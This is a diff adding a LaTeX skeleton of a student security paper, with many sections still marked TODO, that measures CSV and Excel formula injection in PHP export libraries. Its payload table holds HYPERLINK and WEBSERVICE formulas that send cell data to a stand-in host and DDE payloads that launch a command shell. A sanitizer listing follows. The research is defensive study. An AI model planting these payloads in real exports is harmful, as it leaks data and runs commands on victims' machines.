@@ -1,0 +1,334 @@
+%% ===========================================================================
+%% CSV/Excel formula injection při exportu dat z PHP aplikací
+%% Projekt do předmětu SCO (Bezpečné kódování), FIT VUT
+%% Šablona: IEEEtran (conference)
+%%
+%% Překlad: pdflatex main.tex  (2x kvůli referencím)
+%%
+%% Jazyk: kostra je anglicky (doporučeno zadáním). Pro češtinu odkomentuj
+%% babel/czech níže a přepiš nadpisy sekcí.
+%% ===========================================================================
+\documentclass[conference]{IEEEtran}
+\IEEEoverridecommandlockouts
+
+\usepackage{cite}
+\usepackage{amsmath}
+\usepackage{graphicx}
+\usepackage{booktabs}     % kvalitní tabulky (\toprule, \midrule, \bottomrule)
+\usepackage{listings}     % výpisy kódu
+\usepackage{xcolor}
+\usepackage[T1]{fontenc}
+\usepackage[utf8]{inputenc}
+\usepackage{url}
+\usepackage[hidelinks]{hyperref}
+
+% --- Pro češtinu odkomentuj: ---
+% \usepackage[czech]{babel}
+
+% Nastavení výpisů kódu
+\lstset{
+  basicstyle=\footnotesize\ttfamily,
+  breaklines=true,
+  columns=fullflexible,
+  frame=single,
+  showstringspaces=false,
+  language=PHP,
+}
+
+% Zkratka pro monospace payload s escapováním běžných znaků
+\newcommand{\code}[1]{\texttt{#1}}
+
+\begin{document}
+
+\title{Formula Injection in Spreadsheet Exports from PHP Applications:\\
+A Two-Layer Measurement of Libraries and Spreadsheet Clients}
+
+\author{\IEEEauthorblockN{Jméno Příjmení}
+\IEEEauthorblockA{\textit{Faculty of Information Technology} \\
+\textit{Brno University of Technology}\\
+Brno, Czech Republic \\
+xlogin00@stud.fit.vutbr.cz}}
+
+\maketitle
+
+\begin{abstract}
+% TODO (tvoje formulace, ~150-200 slov): co je problém, co jsi udělal
+% (měřicí sada, 4 knihovny + nativní fputcsv, vestavěné ochrany, vlastní
+% formátově závislý sanitizér), jak jsi měřil (dvě vrstvy: soubor a aplikace),
+% a jedno hlavní zjištění jednou větou.
+\end{abstract}
+
+\begin{IEEEkeywords}
+CSV injection, formula injection, spreadsheet security, PHP, data export, Excel, LibreOffice
+\end{IEEEkeywords}
+
+% ===========================================================================
+\section{Introduction}
+% TODO: Co je formula injection, proč vzniká při exportu z webu, proč je to
+% zodpovědnost vývojáře a ne tabulkového procesoru. Drž stručné (~0,75 strany).
+
+% Na konci úvodu ponech odstavec s přínosy:
+\noindent\textbf{Contributions.} % TODO přeformuluj vlastními slovy
+\begin{itemize}
+  \item A reusable payload set covering four effect categories and six trigger characters.
+  \item A comparison of four PHP export libraries and their built-in protections.
+  \item An own, format-aware sanitizer written from scratch.
+  \item A two-layer measurement separating the file layer from the application layer.
+  \item A timeline relating spreadsheet-client defenses to product versions.
+\end{itemize}
+
+% ===========================================================================
+\section{Background and Related Work}
+% TODO: Kettle 2014 (Comma Separated Vulnerabilities), OWASP CSV Injection,
+% CWE-1236, server-side rozšíření (PortSwigger/Bishop Fox). Mechanismy
+% spouštěčů a funkcí (HYPERLINK, WEBSERVICE, DDE).
+% Sem patří i osa verzní závislosti obran (viz Table~\ref{tab:timeline}),
+% ale ZÁVĚR o verzní závislosti napiš sám.
+
+\begin{table}[t]
+\caption{Timeline of spreadsheet-client defenses (sourced facts)}
+\label{tab:timeline}
+\centering
+\footnotesize
+\begin{tabular}{@{}p{1.6cm}p{6.0cm}@{}}
+\toprule
+\textbf{Date} & \textbf{Defense / change} \\
+\midrule
+2014-08 & First public write-up of formula injection~\cite{kettle2014}. \\
+2017-11 & Advisory 4053440: registry workarounds for DDE~\cite{adv170021}. \\
+2018-01 & ADV170021 adds DDE toggles and Trust Center options to Excel~\cite{adv170021}. \\
+2019-08 & Office~365 (\textgreater{}=1902) disables DDE server launch by default~\cite{ddeexcel}. \\
+2022-01 & KB5010321 disables DDE server launch across supported versions~\cite{ddeexcel}. \\
+2010    & Protected View introduced; triggered by Mark of the Web~\cite{protectedview}. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+% ===========================================================================
+\section{Threat Model}
+% TODO: útočník vkládá payload do pole aplikace; oběť (admin) exportuje a
+% otevře soubor; cíle = vyhodnocení / exfiltrace / spuštění příkazu.
+% Explicitně uveď předpoklad: lokální soubor bez Mark of the Web = nejhorší případ.
+
+% ===========================================================================
+\section{Methodology}
+
+\subsection{Payload Set}
+% TODO: krátký popis struktury (id, payload, trigger, category).
+The payload set is stored as data separate from code. Each record has an
+identifier, the payload string, the trigger character, an effect category,
+and a description. Table~\ref{tab:payloads} lists the set.
+
+\begin{table*}[t]
+\caption{Payload set (13 payloads, 4 categories, 6 triggers)}
+\label{tab:payloads}
+\centering
+\footnotesize
+\begin{tabular}{@{}ll l p{3.0cm} p{7.0cm}@{}}
+\toprule
+\textbf{ID} & \textbf{Trigger} & \textbf{Category} & \textbf{Description} & \textbf{Payload} \\
+\midrule
+P001 & \code{=}    & formula\_eval      & Basic formula evaluation       & \code{=1+1} \\
+P002 & \code{+}    & formula\_eval      & Plus-triggered formula         & \code{+1+1} \\
+P003 & \code{-}    & formula\_eval      & Minus-triggered formula        & \code{-1+1} \\
+P004 & \code{@}    & formula\_eval      & At-triggered formula           & \code{@SUM(1,1)} \\
+P005 & tab         & formula\_eval      & Leading tab bypasses first-char check & \code{\textbackslash t=1+1} \\
+P006 & cr          & formula\_eval      & Leading CR bypasses first-char check  & \code{\textbackslash r=1+1} \\
+P007 & space       & formula\_eval      & Leading space, control case (expect text) & \code{\textvisiblespace =1+1} \\
+P008 & \code{=}    & link\_exfiltration & Link carries neighbor cell in URL & \code{=HYPERLINK("http://127.0.0.1:8000/?d="\&B2,"Detail")} \\
+P009 & \code{+}    & link\_exfiltration & Exfiltration link, plus trigger & \code{+HYPERLINK("http://exfil.invalid/?d="\&C2,"Detail")} \\
+P010 & \code{=}    & external\_request  & Automatic external request with data & \code{=WEBSERVICE("http://127.0.0.1:8000/?d="\&B2)} \\
+P011 & \code{=}    & dde                & DDE launching calculator (benign proof) & \code{=cmd|' /C calc'!A0} \\
+P012 & \code{@}    & dde                & DDE, at trigger & \code{@SUM(1+1)*cmd|' /C calc'!A0} \\
+P013 & \code{-}    & dde                & DDE, minus trigger & \code{-2+3+cmd|' /C calc'!A0} \\
+\bottomrule
+\end{tabular}
+\end{table*}
+
+\subsection{Generators and Modes}
+% TODO: 4 knihovny + nativní fputcsv; tři režimy (default / built-in protection /
+% own sanitizer); proč jen výchozí volání knihoven.
+We export the same rows through native \code{fputcsv}, \code{league/csv},
+PhpSpreadsheet, and OpenSpout, each in up to three modes: default use, the
+library's built-in protection, and our own sanitizer. Exact versions are in
+Table~\ref{tab:env}.
+
+\subsection{Two-Layer Measurement}
+% TODO: zdůvodni dvě vrstvy.
+We measure on two layers. The \emph{file layer} asks whether the library
+stored a payload as a formula cell or as text (inspected directly in the
+XLSX XML). The \emph{application layer} asks what the spreadsheet client does
+on open, recorded with the codes in Table~\ref{tab:appresults}.
+
+\subsection{Environment}
+\begin{table}[t]
+\caption{Measurement environment}
+\label{tab:env}
+\centering
+\footnotesize
+\begin{tabular}{@{}ll@{}}
+\toprule
+\textbf{Component} & \textbf{Version} \\
+\midrule
+PHP                       & 8.3.6 \\
+phpoffice/phpspreadsheet  & 5.11.0 \\
+league/csv                & 9.29.0 \\
+openspout/openspout       & 5.3.0 \\
+phpunit/phpunit (dev)     & 12.5.44 \\
+Microsoft Excel           & % TODO: přesný build (Soubor -> Účet -> O aplikaci)
+ \\
+LibreOffice Calc          & % TODO: verze
+ \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+% ===========================================================================
+\section{Implementation}
+% TODO: architektura nástroje (data -> generátor -> výstup -> inspektor),
+% testy. Krátký popis vlastního sanitizéru; listing níže.
+
+The sanitizer is format-aware. For CSV it prefixes a value that starts with a
+trigger character with an apostrophe, but leaves values that are a complete
+valid number unchanged. For XLSX it does not alter the value; the generator
+writes the cell with an explicit string type.
+
+\begin{lstlisting}[caption={Core of the CSV sanitizer},label={lst:san}]
+const CSV_FORMULA_TRIGGERS = ['=', '+', '-', '@', "\t", "\r"];
+const CSV_NUMBER_PATTERN = '/^-?\d+(\.\d+)?$/D';
+
+function sanitize_csv_value(string $value): string {
+    if (preg_match(CSV_NUMBER_PATTERN, $value) === 1) {
+        return $value;
+    }
+    if ($value !== '' && in_array($value[0], CSV_FORMULA_TRIGGERS, true)) {
+        return "'" . $value;
+    }
+    return $value;
+}
+\end{lstlisting}
+
+% ===========================================================================
+\section{Results}
+
+\subsection{File Layer: Formula vs. Text}
+% Tabulka předvyplněná z results/cell_types.csv (výchozí režim knihoven).
+% TODO: popiš trendy vlastními slovy (jen = se stává vzorcem; rozdíl u DDE).
+Table~\ref{tab:celltypes} shows how each XLSX library stored each payload in
+default mode. In the sanitized/explicit modes (not shown) every payload was
+stored as text.
+
+\begin{table}[t]
+\caption{File-layer result: cell type in default mode (XLSX)}
+\label{tab:celltypes}
+\centering
+\footnotesize
+\begin{tabular}{@{}lll@{}}
+\toprule
+\textbf{ID (trigger)} & \textbf{OpenSpout} & \textbf{PhpSpreadsheet} \\
+\midrule
+P001 (\code{=})      & formula & formula \\
+P002 (\code{+})      & string  & string  \\
+P003 (\code{-})      & string  & string  \\
+P004 (\code{@})      & string  & string  \\
+P005 (tab)           & string  & string  \\
+P006 (cr)            & string  & string  \\
+P007 (space)         & string  & string  \\
+P008 (\code{=})      & formula & formula \\
+P009 (\code{+})      & string  & string  \\
+P010 (\code{=})      & formula & formula\textsuperscript{a} \\
+P011 (\code{=}, DDE) & formula & string \\
+P012 (\code{@}, DDE) & string  & string  \\
+P013 (\code{-}, DDE) & string  & string  \\
+\bottomrule
+\end{tabular}
+\\[2pt]
+\raggedright\textsuperscript{a}\,PhpSpreadsheet stores WEBSERVICE in the modern
+\code{\_xlfn.} form; OpenSpout stores the legacy form for P001/P008/P010.
+\end{table}
+
+\subsection{Application Layer}
+% PRÁZDNÁ ŠABLONA — vyplň po ručním měření z results/app_results.csv.
+% Kódy: S=silent, D=after dialog, N=not evaluated, E=formula-but-error, C=file repaired/corrupt.
+Table~\ref{tab:appresults} records the behavior on open.
+% TODO: vyplnit buňky kódy po měření; pak popsat v textu.
+
+\begin{table}[t]
+\caption{Application-layer result (default mode). Codes: S silent, D after dialog, N not evaluated, E formula error, C file repaired}
+\label{tab:appresults}
+\centering
+\footnotesize
+\begin{tabular}{@{}llcc@{}}
+\toprule
+\textbf{ID} & \textbf{Format} & \textbf{Excel} & \textbf{LibreOffice} \\
+\midrule
+P001 & CSV  & % TODO
+ & % TODO
+ \\
+P001 & XLSX & % TODO
+ & % TODO
+ \\
+% TODO: doplň zbylé payloady / formáty podle app_results.csv
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Cost of Sanitization on Legitimate Values}
+% Tabulka předvyplněná z results/legit_impact.csv.
+Table~\ref{tab:legit} shows the effect of the CSV sanitizer on legitimate
+values. Two of six values (both complete numbers) are left unchanged.
+
+\begin{table}[t]
+\caption{Cost of sanitization on legitimate values (CSV)}
+\label{tab:legit}
+\centering
+\footnotesize
+\begin{tabular}{@{}llll@{}}
+\toprule
+\textbf{ID} & \textbf{Original} & \textbf{Sanitized} & \textbf{Changed} \\
+\midrule
+L001 & \code{-150}             & \code{-150}              & no  \\
+L002 & \code{-12.5}            & \code{-12.5}             & no  \\
+L003 & \code{+420 777 123 456} & \code{'+420 777 123 456} & yes \\
+L004 & \code{@kuba\_dev}       & \code{'@kuba\_dev}       & yes \\
+L005 & \code{-- ...}           & \code{'-- ...}           & yes \\
+L006 & \code{=== ... ===}      & \code{'=== ... ===}      & yes \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Own Sanitizer vs. Built-in Protection}
+% TODO: srovnání s league/csv EscapeFormula a PhpSpreadsheet setCellValueExplicit.
+% Fakt: na všech payloadech dává tvůj CSV sanitizér stejný výstup jako EscapeFormula,
+% liší se jen ponecháním čísel beze změny. Interpretaci napiš sám.
+
+% ===========================================================================
+\section{Discussion}
+% TODO (nejvíc tvého myšlení): dvouvrstvý model (knihovna rozhoduje o zápisu,
+% aplikace o spuštění); které dialogy jsou skutečná obrana a které formátový šum;
+% proč je sanitizace formátově závislá; verzní závislost obran.
+
+% ===========================================================================
+\section{Limitations}
+% TODO: MOTW vynechán; bez Google Sheets a síťového listeneru v měření;
+% přiřazení dialogu v jednosouborovém režimu; zbytkové riziko přepisu buňky
+% v Excelu (F2+Enter); testovány jen knihovny bez vestavěné ochrany.
+
+% ===========================================================================
+\section{Conclusion and Future Work}
+% TODO: shrnutí bez nových faktů; co dál.
+
+% ===========================================================================
+\begin{thebibliography}{00}
+\bibitem{kettle2014} J. Kettle, ``Comma Separated Vulnerabilities,'' 2014. [Online]. Available: \url{https://portswigger.net/research/comma-separated-vulnerabilities}
+\bibitem{owasp} OWASP, ``CSV Injection.'' [Online]. Available: \url{https://owasp.org/www-community/attacks/CSV_Injection}
+\bibitem{cwe1236} MITRE, ``CWE-1236: Improper Neutralization of Formula Elements in a CSV File.'' [Online]. Available: \url{https://cwe.mitre.org/data/definitions/1236.html}
+\bibitem{portswigger} PortSwigger, ``Formula injection heads to the server side.'' [Online]. Available: \url{https://portswigger.net/daily-swig/formula-injection-heads-server-side}
+\bibitem{adv170021} Microsoft, ``ADV170021: Microsoft Office Defense in Depth Update.'' [Online]. Available: \url{https://msrc.microsoft.com/security-guidance/advisory/ADV170021}
+\bibitem{ddeexcel} Microsoft, ``Manage DDE and OLE activation security settings in Excel (KB5010321).'' [Online]. Available: \url{https://support.microsoft.com/help/5010321}
+\bibitem{extcontent} Microsoft, ``Block or unblock external content in Office documents.'' [Online]. Available: \url{https://support.microsoft.com/en-us/topic/10204ae0-0621-411f-b0d6-575b0847a795}
+\bibitem{protectedview} Microsoft, ``Protected View in Office 2010.'' [Online]. Available: \url{https://learn.microsoft.com/en-us/archive/blogs/office2010/protected-view-in-office-2010}
+% TODO: doplň citace knihoven (phpspreadsheet, league/csv, openspout) a cokoli dalšího.
+\end{thebibliography}
+
+\end{document}
